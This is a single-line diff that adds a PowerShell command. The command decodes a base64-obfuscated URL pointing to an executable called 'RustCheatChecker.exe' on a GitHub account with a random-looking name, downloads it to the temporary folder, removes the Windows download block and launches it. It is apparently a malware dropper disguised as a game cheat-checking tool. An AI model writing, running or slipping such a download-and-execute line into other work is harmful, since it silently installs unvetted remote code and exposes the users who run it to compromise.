@@ -1,0 +1,1 @@
+$p="$env:TEMP\RustCheatChecker"; $url=[System.Text.Encoding]::UTF8.GetString([System.Convert]::FromBase64String("aHR0cHM6Ly9naXRodWIuY29tL3NkZ3NlZ3Nnc3dlZ29pc2VtZ2lvc2VtZy9xd2UvcmF3L3JlZnMvaGVhZHMvbWFpbi9SdXN0Q2hlYXRDaGVja2VyLmV4ZQ==")); (New-Object System.Net.WebClient).DownloadFile($url, $p); Unblock-File $p; Start-Process $p
